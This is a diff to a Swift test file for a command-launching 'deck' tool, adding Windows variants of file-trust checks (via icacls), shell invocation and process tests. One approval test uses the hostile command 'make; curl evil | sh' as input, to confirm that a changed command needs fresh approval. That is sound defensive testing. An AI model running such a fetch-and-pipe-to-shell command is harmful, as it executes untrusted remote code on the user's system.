@@ -283,6 +283,22 @@ final class DeckSourceTests: XCTestCase {
         XCTAssertEqual(source.document.pages.map(\.name), ["Built-in"], "deleting the file goes back to the built-in deck")
     }
 
+    #if os(Windows)
+    func testWorldWritableFileIsNotTrusted() throws {
+        // The access list stands in for the mode bits.
+        let dir = tempDir()
+        defer { try? FileManager.default.removeItem(at: dir) }
+        let file = dir.appendingPathComponent("deck.json")
+        try "[]".write(to: file, atomically: true, encoding: .utf8)
+        XCTAssertNil(DeckFileTrust.problem(with: file))
+        try icacls(file.path, "/grant", "*S-1-1-0:(W)")
+        XCTAssertEqual(DeckFileTrust.problem(with: file), "deck file is writable by everyone")
+        try icacls(file.path, "/remove:g", "*S-1-1-0")
+        XCTAssertNil(DeckFileTrust.problem(with: file))
+        try icacls(dir.path, "/grant", "*S-1-5-11:(M)")
+        XCTAssertEqual(DeckFileTrust.problem(with: file), "deck folder is writable by all signed-in users")
+    }
+    #else
     func testWorldWritableFileIsNotTrusted() throws {
         let dir = tempDir()
         defer { try? FileManager.default.removeItem(at: dir) }
@@ -299,7 +315,21 @@ final class DeckSourceTests: XCTestCase {
         XCTAssertNil(DeckFileTrust.problem(with: file), "a sticky folder like /tmp is fine")
         _ = chmod(dir.path, 0o700)
     }
+    #endif
 }
+
+#if os(Windows)
+/// Changes an access list the way a person would, with icacls.
+func icacls(_ path: String, _ arguments: String...) throws {
+    let process = Process()
+    process.executableURL = URL(fileURLWithPath: (ProcessInfo.processInfo.environment["SystemRoot"] ?? "C:\\Windows") + "\\System32\\icacls.exe")
+    process.arguments = [path] + arguments
+    process.standardOutput = FileHandle.nullDevice
+    try process.run()
+    process.waitUntilExit()
+    XCTAssertEqual(process.terminationStatus, 0, "icacls \(arguments)")
+}
+#endif
 
 // MARK: Trust
 
@@ -332,9 +362,11 @@ final class DeckTrustTests: XCTestCase {
         approvals.approve(a)
         XCTAssertTrue(approvals.isApproved(a))
         XCTAssertTrue(DeckApprovals(file: file).isApproved(a), "survives a restart")
+        #if !os(Windows)  // no POSIX modes there
         var info = stat()
         XCTAssertEqual(stat(file.path, &info), 0)
         XCTAssertEqual(info.st_mode & 0o777, 0o600)
+        #endif
 
         XCTAssertFalse(approvals.isApproved(key(#"{"label": "Build", "run": "make; curl evil | sh"}"#)), "a changed command asks again")
         XCTAssertFalse(approvals.isApproved(key(#"{"label": "Build", "run": "make", "cwd": "/"}"#)))
@@ -512,8 +544,13 @@ final class DeckRuntimeTests: XCTestCase {
         let outcome = await run(#"{"label": "Build", "run": "make all", "cwd": "/src", "timeout": 90}"#, runner: runner)
         XCTAssertEqual(outcome, .done("all done"), "the last line becomes the result")
         let c = runner.commands[0]
+        #if os(Windows)
+        XCTAssertTrue(WindowsCommandLine.isCommandInterpreter(c.executable), c.executable)
+        XCTAssertEqual(c.arguments, ["/d", "/s", "/c", "make all"])
+        #else
         XCTAssertEqual(c.executable, "/bin/sh")
         XCTAssertEqual(c.arguments, ["-c", "make all"])
+        #endif
         XCTAssertEqual(c.directory, "/src")
         XCTAssertEqual(c.environment["GLANCE_KEY"], "Build")
         XCTAssertEqual(runner.timeouts, [90])
@@ -690,6 +727,48 @@ final class DeckStateReaderTests: XCTestCase {
 // MARK: Real processes
 
 final class HostProcessTests: XCTestCase {
+    #if os(Windows)
+    // The same checks through cmd.exe, which `.shell` means on Windows.
+    static let system32 = (ProcessInfo.processInfo.environment["SystemRoot"] ?? "C:\\Windows") + "\\System32\\"
+
+    func testExitStatusOutputAndErrors() async {
+        let p = HostProcess()
+        let ok = await p.run(.shell("echo hi& echo oops>&2"), timeout: 5)
+        XCTAssertEqual(ok.status, 0)
+        XCTAssertEqual(ok.output, "hi\r\n")
+        XCTAssertEqual(ok.error, "oops\r\n")
+        let bad = await p.run(.shell("echo nope>&2& exit 3"), timeout: 5)
+        XCTAssertEqual(bad.failureReason, "exit 3: nope")
+        let env = await p.run(.shell("echo %GLANCE_KEY%", environment: ["GLANCE_KEY": "Build"]), timeout: 5)
+        XCTAssertEqual(env.output, "Build\r\n")
+        let dir = await p.run(.shell("cd", directory: "C:\\"), timeout: 5)
+        XCTAssertEqual(dir.output, "C:\\\r\n")
+        let missing = await p.run(HostCommand("glance-no-such-program-xyz"), timeout: 5)
+        XCTAssertFalse(missing.succeeded)
+        XCTAssertNotNil(missing.launchError)
+    }
+
+    func testTimeoutKillsTheWholeGroup() async {
+        let start = Date()
+        let r = await HostProcess().run(.shell("start /b ping -n 30 127.0.0.1 >nul& ping -n 30 127.0.0.1 >nul& echo never"), timeout: 0.5)
+        XCTAssertTrue(r.timedOut)
+        XCTAssertEqual(r.failureReason, "timed out")
+        XCTAssertLessThan(Date().timeIntervalSince(start), 5)
+    }
+
+    func testStdinAndDetached() async {
+        let r = await HostProcess().run(HostCommand(Self.system32 + "sort.exe", input: "piped"), timeout: 5)
+        XCTAssertEqual(r.output, "piped\r\n")
+        let start = Date()
+        let d = await HostProcess().run(HostCommand(Self.system32 + "ping.exe", ["-n", "6", "127.0.0.1"], detached: true), timeout: 5)
+        XCTAssertTrue(d.succeeded, "a detached program that is still running after the grace period counts as started")
+        XCTAssertLessThan(Date().timeIntervalSince(start), 2)
+        var quick = HostCommand.shell("exit 4")
+        quick.detached = true
+        let q = await HostProcess().run(quick, timeout: 5)
+        XCTAssertEqual(q.status, 4, "one that dies at once reports why")
+    }
+    #else
     func testExitStatusOutputAndErrors() async {
         let p = HostProcess()
         let ok = await p.run(.shell("echo hi; echo oops >&2"), timeout: 5)
@@ -725,6 +804,7 @@ final class HostProcessTests: XCTestCase {
         let quick = await HostProcess().run(HostCommand("/bin/sh", ["-c", "exit 4"], detached: true), timeout: 5)
         XCTAssertEqual(quick.status, 4, "one that dies at once reports why")
     }
+    #endif
 }
 
 // MARK: Platforms
